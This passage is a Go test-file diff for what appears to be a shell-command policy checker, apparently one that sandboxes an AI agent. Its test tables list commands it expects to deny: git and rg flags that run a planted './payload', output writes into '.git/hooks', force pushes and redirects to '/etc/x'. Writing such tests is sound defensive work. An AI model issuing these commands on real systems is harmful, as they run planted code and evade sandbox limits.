 			t.Errorf("time %s: got %v, want %v", cmd, got, want)
 		}
 	}
-	if got, _ := decide("time git status", cwd, cfg, env); got.Kind != kindAllow {
+	if got, _ := Decide("time git status", cwd, cfg, env); got.Kind != KindAllow {
 		t.Errorf("time git status: got %s (%s), want allow", got.Kind, got.Reason)
 	}
 
-	mkExe(t, bin, "rg")
+	testenv.WriteExe(t, bin, "rg")
 	for cmd, want := range map[string]OutcomeKind{
-		"git fetch":                               kindAllow,
-		"git fetch origin":                        kindAllow,
-		"git fetch --all":                         kindAllow,
-		"git fetch --prune":                       kindAllow,
-		"git fetch --upload-pack=./payload .":     kindDeny,
-		"git fetch --upload-pack ./payload .":     kindDeny,
-		"git fetch --all --upload-pack=./payload": kindDeny,
-		"git fetch --upl=./payload .":             kindUndecided,
-		"git fetch ./planted":                     kindUndecided,
-		"git log --oneline -5":                    kindAllow,
-		"git log --output=.git/hooks/x":           kindDeny,
-		"git diff --output .git/hooks/x":          kindDeny,
-		"git show HEAD --output=x":                kindDeny,
-		"rg x .":                                  kindAllow,
-		"rg --hostname-bin=./payload x .":         kindDeny,
-		"rg --pre ./payload x .":                  kindDeny,
+		"git fetch":                               KindAllow,
+		"git fetch origin":                        KindAllow,
+		"git fetch --all":                         KindAllow,
+		"git fetch --prune":                       KindAllow,
+		"git fetch --upload-pack=./payload .":     KindDeny,
+		"git fetch --upload-pack ./payload .":     KindDeny,
+		"git fetch --all --upload-pack=./payload": KindDeny,
+		"git fetch --upl=./payload .":             KindUndecided,
+		"git fetch ./planted":                     KindUndecided,
+		"git log --oneline -5":                    KindAllow,
+		"git log --output=.git/hooks/x":           KindDeny,
+		"git diff --output .git/hooks/x":          KindDeny,
+		"git show HEAD --output=x":                KindDeny,
+		"rg x .":                                  KindAllow,
+		"rg --hostname-bin=./payload x .":         KindDeny,
+		"rg --pre ./payload x .":                  KindDeny,
 	} {
-		if got, _ := decide(cmd, cwd, cfg, env); got.Kind != want {
+		if got, _ := Decide(cmd, cwd, cfg, env); got.Kind != want {
 			t.Errorf("%s: got %s (%s), want %s", cmd, got.Kind, got.Reason, want)
 		}
 	}
 }
 
 func TestStarterRulesKeepForcePushesDenied(t *testing.T) {
-	starter := strings.Replace(readFile(t, "../conf/global-rules.starter"), "trust /bin\n", "trust $BIN\n", 1)
+	starter := strings.Replace(testenv.ReadFile(t, "../../conf/global-rules.starter"), "trust /bin\n", "trust $BIN\n", 1)
 	f := newOverrides(t, starter, "allow git push ANY\n")
-	f.decides(kindAllow, "git push", "git push origin main")
-	f.decidesBecause(kindDeny, "force pushes", "git push --force", "git push -f", "git push -uf origin", "git push --force-with-lease=main")
+	f.decides(KindAllow, "git push", "git push origin main")
+	f.decidesBecause(KindDeny, "force pushes", "git push --force", "git push -f", "git push -uf origin", "git push --force-with-lease=main")
 }
 
 func TestPolicyProbesPathOnlyUnderNono(t *testing.T) {
 	f := newPolicy(t, "")
 	cfg := f.loads()
-	f.env.path = t.TempDir() + ":" + f.bin
+	f.env.path = t.TempDir() + ":" + f.Bin
 	f.env.probe = func(string) string { return "changed" }
-	for mode, want := range map[string]OutcomeKind{"nono": kindDeny, "dangerously-none": kindAllow} {
-		cfg.sandboxMode = mode
-		if got, _ := decide("git status", f.proj, cfg, f.env); got.Kind != want {
+	for mode, want := range map[string]OutcomeKind{"nono": KindDeny, "dangerously-none": KindAllow} {
+		cfg.SandboxMode = mode
+		if got, _ := Decide("git status", f.Proj, cfg, f.env); got.Kind != want {
 			t.Errorf("sandbox %s: got %s (%s), want %s", mode, got.Kind, got.Reason, want)
 		}
+	}
+}
+
+func TestDenialOutsideSegments(t *testing.T) {
+	for command, want := range map[string]string{
+		"git status > out":            "",
+		"git status > /etc/x":         "write redirect escapes the allowed directories: /etc/x",
+		"[[ $X ]] && git status":      "parameter or arithmetic expansion is not allowed",
+		"[[ $X ]] && git status > /x": "write redirect escapes the allowed directories: /x",
+		"git $X":                      "",
+		"A=$X git status":             "",
+	} {
+		if got := DenialOutsideSegments(command, "/p", Environ{}); (got == "") != (want == "") || !strings.HasPrefix(got, want) {
+			t.Errorf("%q: %q, want %q", command, got, want)
+		}
+	}
+}
+
+func TestSegmentLog(t *testing.T) {
+	f := newPolicy(t, "deny rm ANY reason \"delete by name\"\n")
+	_, logs := Decide(`git status "$(echo)" < x && rm x`, f.Proj, f.loads(), f.env)
+	type line struct{ argv, tokens, resolved, decision, rule, reason string }
+	var got []line
+	for _, cl := range logs {
+		got = append(got, line{strings.Join(cl.Argv, " "), strings.Join(cl.Tokens(), " "), cl.Resolved, cl.Decision, cl.Rule, cl.Reason()})
+	}
+	want := []line{
+		{"git status <subst>", "git status " + substToken, f.Bin + "/git", "allow", "allow git status ANY", ""},
+		{"echo", "echo", "builtin", "allow", "", ""},
+		{"rm x", "rm x", f.Bin + "/rm", "deny", "deny rm ANY", "denied by rule: deny rm ANY — delete by name"},
+	}
+	if !slices.Equal(got, want) || !logs[0].StdinFed || logs[1].StdinFed {
+		t.Errorf("got  %q\nwant %q", got, want)
 	}
 }
